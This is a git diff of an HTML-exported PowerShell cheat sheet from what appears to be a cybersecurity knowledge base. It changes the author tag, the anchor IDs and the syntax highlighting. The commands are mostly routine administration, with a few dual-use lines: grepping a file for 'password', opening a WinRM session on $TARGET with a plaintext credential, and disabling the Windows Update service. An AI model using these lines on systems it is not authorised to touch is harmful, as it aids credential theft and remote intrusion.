@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:25 -->
+<!-- 2026-08-07 Fri 15:46 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>PowerShell</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,16 +868,16 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgb4c7393">Core Concepts</a></li>
-<li><a href="#org3dcebde">Navigation and File System</a></li>
-<li><a href="#orgf3fdb91">Process and Service Management</a></li>
-<li><a href="#orgf8e347f">Networking</a></li>
-<li><a href="#orgf172c7d">Remote Management</a></li>
-<li><a href="#orgce446e0">User and Group Management</a></li>
-<li><a href="#orge403e04">Registry</a></li>
-<li><a href="#org0dd783f">Useful One-Liners</a></li>
-<li><a href="#orgf96bb0c">Event Log Queries</a></li>
-<li><a href="#org1aa2eeb">Tips</a></li>
+<li><a href="#orgd4316a5">Core Concepts</a></li>
+<li><a href="#org420a25c">Navigation and File System</a></li>
+<li><a href="#org8c529c8">Process and Service Management</a></li>
+<li><a href="#org4be024d">Networking</a></li>
+<li><a href="#org74c55c8">Remote Management</a></li>
+<li><a href="#org6d4f1e6">User and Group Management</a></li>
+<li><a href="#orgea032a8">Registry</a></li>
+<li><a href="#org829a4bf">Useful One-Liners</a></li>
+<li><a href="#orga545f1e">Event Log Queries</a></li>
+<li><a href="#orgbd367ee">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -914,283 +896,283 @@ Related: <a href="20260206T060445--core-windows-processes__cybersecurity.html">C
          <a href="20260314T005758--windows-privilege-escalation__concept_cybersecurity.html">Windows Privilege Escalation</a>
          <a href="20260617T103542--evil-winrm__cybersecurity_tool.html">evil-winrm</a>
 </p>
-<div id="outline-container-orgb4c7393" class="outline-2">
-<h2 id="orgb4c7393">Core Concepts</h2>
-<div class="outline-text-2" id="text-orgb4c7393">
+<div id="outline-container-orgd4316a5" class="outline-2">
+<h2 id="orgd4316a5">Core Concepts</h2>
+<div class="outline-text-2" id="text-orgd4316a5">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_ce6e3533e9f5434d93385cff9e8aad92>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_b60fef38fdfa48ffbbd65b7704a06c0d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_ce6e3533e9f5434d93385cff9e8aad92=document.querySelector('button[name=btn_ce6e3533e9f5434d93385cff9e8aad92]');
-copyBtnbtn_ce6e3533e9f5434d93385cff9e8aad92.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Cmdlet format: Verb-Noun\nGet-Process\nStop-Service -Name \"wuauserv\"\n\n# Pipeline — pass objects between cmdlets\nGet-Process | Where-Object {$_.CPU -gt 100} | Select-Object Name, CPU\n\n# Get help\nGet-Help Get-Process\nGet-Help Get-Process -Examples\nGet-Command *service*         # find cmdlets matching a pattern\n\n# Aliases (common Linux equivalents)\nls   # Get-ChildItem\ncd   # Set-Location\ncat  # Get-Content\nps   # Get-Process\nkill # Stop-Process\n`);copyBtnbtn_ce6e3533e9f5434d93385cff9e8aad92.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ce6e3533e9f5434d93385cff9e8aad92.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_b60fef38fdfa48ffbbd65b7704a06c0d=document.querySelector('button[name=btn_b60fef38fdfa48ffbbd65b7704a06c0d]');
+copyBtnbtn_b60fef38fdfa48ffbbd65b7704a06c0d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Cmdlet format: Verb-Noun\nGet-Process\nStop-Service -Name \"wuauserv\"\n\n# Pipeline — pass objects between cmdlets\nGet-Process | Where-Object {$_.CPU -gt 100} | Select-Object Name, CPU\n\n# Get help\nGet-Help Get-Process\nGet-Help Get-Process -Examples\nGet-Command *service*         # find cmdlets matching a pattern\n\n# Aliases (common Linux equivalents)\nls   # Get-ChildItem\ncd   # Set-Location\ncat  # Get-Content\nps   # Get-Process\nkill # Stop-Process\n`);copyBtnbtn_b60fef38fdfa48ffbbd65b7704a06c0d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b60fef38fdfa48ffbbd65b7704a06c0d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Cmdlet format: Verb-Noun
-Get-Process
-Stop-Service -Name "wuauserv"
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Cmdlet format: Verb-Noun
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Process</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Stop-Service</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"wuauserv"</span>
 
-# Pipeline — pass objects between cmdlets
-Get-Process | Where-Object {$_.CPU -gt 100} | Select-Object Name, CPU
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Pipeline &#8212; pass objects between cmdlets
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Process</span> | <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Where-Object</span> {<span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">$_</span>.CPU <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">-gt</span> 100} | <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Select-Object</span> Name, CPU
 
-# Get help
-Get-Help Get-Process
-Get-Help Get-Process -Examples
-Get-Command *service*         # find cmdlets matching a pattern
-
-# Aliases (common Linux equivalents)
-ls   # Get-ChildItem
-cd   # Set-Location
-cat  # Get-Content
-ps   # Get-Process
-kill # Stop-Process
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Get help
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Help</span> <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Process</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Help</span> <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Process</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Examples</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Command</span> *service*         <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># find cmdlets matching a pattern
+</span>
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Aliases (common Linux equivalents)
+</span>ls   <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># Get-ChildItem
+</span>cd   <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># Set-Location
+</span>cat  <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># Get-Content
+</span>ps   <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># Get-Process
+</span>kill <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># Stop-Process</span>
 </pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org3dcebde" class="outline-2">
-<h2 id="org3dcebde">Navigation and File System</h2>
-<div class="outline-text-2" id="text-org3dcebde">
+<div id="outline-container-org420a25c" class="outline-2">
+<h2 id="org420a25c">Navigation and File System</h2>
+<div class="outline-text-2" id="text-org420a25c">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_3c3e5494909a4b29b89087f1e3e5aa88>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_f3c9af488d95439baf9787170005b79a>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_3c3e5494909a4b29b89087f1e3e5aa88=document.querySelector('button[name=btn_3c3e5494909a4b29b89087f1e3e5aa88]');
-copyBtnbtn_3c3e5494909a4b29b89087f1e3e5aa88.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Navigation\nSet-Location C:\\Users\nGet-Location                  # pwd equivalent\n\n# List directory\nGet-ChildItem\nGet-ChildItem -Recurse -Filter \"*.config\"\nGet-ChildItem -Hidden         # show hidden files\n\n# File operations\nCopy-Item file.txt C:\\Temp\\\nMove-Item file.txt C:\\Temp\\file_moved.txt\nRemove-Item file.txt\nRemove-Item C:\\Temp\\ -Recurse -Force\nNew-Item -ItemType Directory -Path C:\\Temp\\NewFolder\nNew-Item -ItemType File -Path C:\\Temp\\new.txt\n\n# Read / write files\nGet-Content C:\\file.txt\nSet-Content C:\\file.txt \"content\"\nAdd-Content C:\\file.txt \"append this\"\nGet-Content C:\\file.txt | Select-String \"password\"  # grep equivalent\n`);copyBtnbtn_3c3e5494909a4b29b89087f1e3e5aa88.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3c3e5494909a4b29b89087f1e3e5aa88.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f3c9af488d95439baf9787170005b79a=document.querySelector('button[name=btn_f3c9af488d95439baf9787170005b79a]');
+copyBtnbtn_f3c9af488d95439baf9787170005b79a.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Navigation\nSet-Location C:\\Users\nGet-Location                  # pwd equivalent\n\n# List directory\nGet-ChildItem\nGet-ChildItem -Recurse -Filter \"*.config\"\nGet-ChildItem -Hidden         # show hidden files\n\n# File operations\nCopy-Item file.txt C:\\Temp\\\nMove-Item file.txt C:\\Temp\\file_moved.txt\nRemove-Item file.txt\nRemove-Item C:\\Temp\\ -Recurse -Force\nNew-Item -ItemType Directory -Path C:\\Temp\\NewFolder\nNew-Item -ItemType File -Path C:\\Temp\\new.txt\n\n# Read / write files\nGet-Content C:\\file.txt\nSet-Content C:\\file.txt \"content\"\nAdd-Content C:\\file.txt \"append this\"\nGet-Content C:\\file.txt | Select-String \"password\"  # grep equivalent\n`);copyBtnbtn_f3c9af488d95439baf9787170005b79a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f3c9af488d95439baf9787170005b79a.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Navigation
-Set-Location C:\Users
-Get-Location                  # pwd equivalent
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Navigation
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Set-Location</span> C:\Users
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Location</span>                  <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># pwd equivalent
+</span>
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">List directory
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ChildItem</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ChildItem</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Recurse</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Filter</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"*.config"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ChildItem</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Hidden</span>         <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># show hidden files
+</span>
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">File operations
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Copy-Item</span> file.txt C:\Temp\
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Move-Item</span> file.txt C:\Temp\file_moved.txt
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Remove-Item</span> file.txt
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Remove-Item</span> C:\Temp\ <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Recurse</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Force</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">New-Item</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-ItemType</span> Directory <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Path</span> C:\Temp\NewFolder
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">New-Item</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-ItemType</span> File <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Path</span> C:\Temp\new.txt
 
-# List directory
-Get-ChildItem
-Get-ChildItem -Recurse -Filter "*.config"
-Get-ChildItem -Hidden         # show hidden files
-
-# File operations
-Copy-Item file.txt C:\Temp\
-Move-Item file.txt C:\Temp\file_moved.txt
-Remove-Item file.txt
-Remove-Item C:\Temp\ -Recurse -Force
-New-Item -ItemType Directory -Path C:\Temp\NewFolder
-New-Item -ItemType File -Path C:\Temp\new.txt
-
-# Read / write files
-Get-Content C:\file.txt
-Set-Content C:\file.txt "content"
-Add-Content C:\file.txt "append this"
-Get-Content C:\file.txt | Select-String "password"  # grep equivalent
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Read / write files
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Content</span> C:\file.txt
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Set-Content</span> C:\file.txt <span style="color: var(--clr-string); background-color: var(--bg-string);">"content"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Add-Content</span> C:\file.txt <span style="color: var(--clr-string); background-color: var(--bg-string);">"append this"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Content</span> C:\file.txt | <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Select-String</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"password"</span>  <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># grep equivalent</span>
 </pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf3fdb91" class="outline-2">
-<h2 id="orgf3fdb91">Process and Service Management</h2>
-<div class="outline-text-2" id="text-orgf3fdb91">
+<div id="outline-container-org8c529c8" class="outline-2">
+<h2 id="org8c529c8">Process and Service Management</h2>
+<div class="outline-text-2" id="text-org8c529c8">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_ca907f5f80f44dc68947105668dfb181>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_6b2efc17b8854e8aad1b84170d1518a4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_ca907f5f80f44dc68947105668dfb181=document.querySelector('button[name=btn_ca907f5f80f44dc68947105668dfb181]');
-copyBtnbtn_ca907f5f80f44dc68947105668dfb181.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Processes\nGet-Process\nGet-Process -Name \"explorer\"\nStop-Process -Name \"notepad\" -Force\nStart-Process \"notepad.exe\"\nStart-Process cmd.exe -Verb RunAs   # run as admin\n\n# Services\nGet-Service\nGet-Service -Name \"wuauserv\"\nStart-Service -Name \"wuauserv\"\nStop-Service -Name \"wuauserv\"\nSet-Service -Name \"wuauserv\" -StartupType Disabled\n`);copyBtnbtn_ca907f5f80f44dc68947105668dfb181.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ca907f5f80f44dc68947105668dfb181.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_6b2efc17b8854e8aad1b84170d1518a4=document.querySelector('button[name=btn_6b2efc17b8854e8aad1b84170d1518a4]');
+copyBtnbtn_6b2efc17b8854e8aad1b84170d1518a4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Processes\nGet-Process\nGet-Process -Name \"explorer\"\nStop-Process -Name \"notepad\" -Force\nStart-Process \"notepad.exe\"\nStart-Process cmd.exe -Verb RunAs   # run as admin\n\n# Services\nGet-Service\nGet-Service -Name \"wuauserv\"\nStart-Service -Name \"wuauserv\"\nStop-Service -Name \"wuauserv\"\nSet-Service -Name \"wuauserv\" -StartupType Disabled\n`);copyBtnbtn_6b2efc17b8854e8aad1b84170d1518a4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6b2efc17b8854e8aad1b84170d1518a4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Processes
-Get-Process
-Get-Process -Name "explorer"
-Stop-Process -Name "notepad" -Force
-Start-Process "notepad.exe"
-Start-Process cmd.exe -Verb RunAs   # run as admin
-
-# Services
-Get-Service
-Get-Service -Name "wuauserv"
-Start-Service -Name "wuauserv"
-Stop-Service -Name "wuauserv"
-Set-Service -Name "wuauserv" -StartupType Disabled
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Processes
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Process</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Process</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"explorer"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Stop-Process</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"notepad"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Force</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Start-Process</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"notepad.exe"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Start-Process</span> cmd.exe <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Verb</span> RunAs   <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># run as admin
+</span>
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Services
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Service</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Service</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"wuauserv"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Start-Service</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"wuauserv"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Stop-Service</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"wuauserv"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Set-Service</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"wuauserv"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-StartupType</span> Disabled
 </pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf8e347f" class="outline-2">
-<h2 id="orgf8e347f">Networking</h2>
-<div class="outline-text-2" id="text-orgf8e347f">
+<div id="outline-container-org4be024d" class="outline-2">
+<h2 id="org4be024d">Networking</h2>
+<div class="outline-text-2" id="text-org4be024d">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_b946d22558b14c98950e0b33d3de63b8>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_c289a9538bb14ed481dc11b85d673db4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_b946d22558b14c98950e0b33d3de63b8=document.querySelector('button[name=btn_b946d22558b14c98950e0b33d3de63b8]');
-copyBtnbtn_b946d22558b14c98950e0b33d3de63b8.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Network configuration\nGet-NetIPAddress\nGet-NetAdapter\nTest-NetConnection google.com -Port 443    # test connectivity + port\n\n# DNS\nResolve-DnsName google.com\nResolve-DnsName -Type MX google.com\n\n# Active connections (netstat equivalent)\nGet-NetTCPConnection\nGet-NetTCPConnection -State Established\nGet-NetTCPConnection -LocalPort 443\n\n# Firewall\nGet-NetFirewallRule | Where-Object {$_.Enabled -eq \"True\"}\nNew-NetFirewallRule -DisplayName \"Allow 8080\" -Direction Inbound -Port 8080 -Protocol TCP -Action Allow\n`);copyBtnbtn_b946d22558b14c98950e0b33d3de63b8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b946d22558b14c98950e0b33d3de63b8.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c289a9538bb14ed481dc11b85d673db4=document.querySelector('button[name=btn_c289a9538bb14ed481dc11b85d673db4]');
+copyBtnbtn_c289a9538bb14ed481dc11b85d673db4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Network configuration\nGet-NetIPAddress\nGet-NetAdapter\nTest-NetConnection google.com -Port 443    # test connectivity + port\n\n# DNS\nResolve-DnsName google.com\nResolve-DnsName -Type MX google.com\n\n# Active connections (netstat equivalent)\nGet-NetTCPConnection\nGet-NetTCPConnection -State Established\nGet-NetTCPConnection -LocalPort 443\n\n# Firewall\nGet-NetFirewallRule | Where-Object {$_.Enabled -eq \"True\"}\nNew-NetFirewallRule -DisplayName \"Allow 8080\" -Direction Inbound -Port 8080 -Protocol TCP -Action Allow\n`);copyBtnbtn_c289a9538bb14ed481dc11b85d673db4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c289a9538bb14ed481dc11b85d673db4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Network configuration
-Get-NetIPAddress
-Get-NetAdapter
-Test-NetConnection google.com -Port 443    # test connectivity + port
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Network configuration
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-NetIPAddress</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-NetAdapter</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Test-NetConnection</span> google.com <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Port</span> 443    <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># test connectivity + port
+</span>
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">DNS
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Resolve-DnsName</span> google.com
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Resolve-DnsName</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Type</span> MX google.com
 
-# DNS
-Resolve-DnsName google.com
-Resolve-DnsName -Type MX google.com
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Active connections (netstat equivalent)
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-NetTCPConnection</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-NetTCPConnection</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-State</span> Established
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-NetTCPConnection</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-LocalPort</span> 443
 
-# Active connections (netstat equivalent)
-Get-NetTCPConnection
-Get-NetTCPConnection -State Established
-Get-NetTCPConnection -LocalPort 443
-
-# Firewall
-Get-NetFirewallRule | Where-Object {$_.Enabled -eq "True"}
-New-NetFirewallRule -DisplayName "Allow 8080" -Direction Inbound -Port 8080 -Protocol TCP -Action Allow
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Firewall
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-NetFirewallRule</span> | <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Where-Object</span> {<span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">$_</span>.Enabled <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">-eq</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"True"</span>}
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">New-NetFirewallRule</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-DisplayName</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"Allow 8080"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Direction</span> Inbound <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Port</span> 8080 <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Protocol</span> TCP <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Action</span> Allow
 </pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf172c7d" class="outline-2">
-<h2 id="orgf172c7d">Remote Management</h2>
-<div class="outline-text-2" id="text-orgf172c7d">
+<div id="outline-container-org74c55c8" class="outline-2">
+<h2 id="org74c55c8">Remote Management</h2>
+<div class="outline-text-2" id="text-org74c55c8">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_8f3323df2a984892a83d5f85a34bad42>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_1b18f7e7ff0a4bf3b0572222d728820b>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8f3323df2a984892a83d5f85a34bad42=document.querySelector('button[name=btn_8f3323df2a984892a83d5f85a34bad42]');
-copyBtnbtn_8f3323df2a984892a83d5f85a34bad42.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# WinRM must be enabled on target: Enable-PSRemoting\n# Run commands on remote machine\nInvoke-Command -ComputerName $TARGET -ScriptBlock { Get-Process }\n\n# Interactive remote session\nEnter-PSSession -ComputerName $TARGET\nEnter-PSSession -ComputerName $TARGET -Credential (Get-Credential)\nExit-PSSession\n\n# Pass credentials without prompt\n$cred = New-Object System.Management.Automation.PSCredential(\"user\", (ConvertTo-SecureString \"pass\" -AsPlainText -Force))\nEnter-PSSession -ComputerName $TARGET -Credential $cred\n`);copyBtnbtn_8f3323df2a984892a83d5f85a34bad42.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8f3323df2a984892a83d5f85a34bad42.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_1b18f7e7ff0a4bf3b0572222d728820b=document.querySelector('button[name=btn_1b18f7e7ff0a4bf3b0572222d728820b]');
+copyBtnbtn_1b18f7e7ff0a4bf3b0572222d728820b.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# WinRM must be enabled on target: Enable-PSRemoting\n# Run commands on remote machine\nInvoke-Command -ComputerName $TARGET -ScriptBlock { Get-Process }\n\n# Interactive remote session\nEnter-PSSession -ComputerName $TARGET\nEnter-PSSession -ComputerName $TARGET -Credential (Get-Credential)\nExit-PSSession\n\n# Pass credentials without prompt\n$cred = New-Object System.Management.Automation.PSCredential(\"user\", (ConvertTo-SecureString \"pass\" -AsPlainText -Force))\nEnter-PSSession -ComputerName $TARGET -Credential $cred\n`);copyBtnbtn_1b18f7e7ff0a4bf3b0572222d728820b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1b18f7e7ff0a4bf3b0572222d728820b.innerHTML = '&#10697;'}, 3000);
 });
 </script>
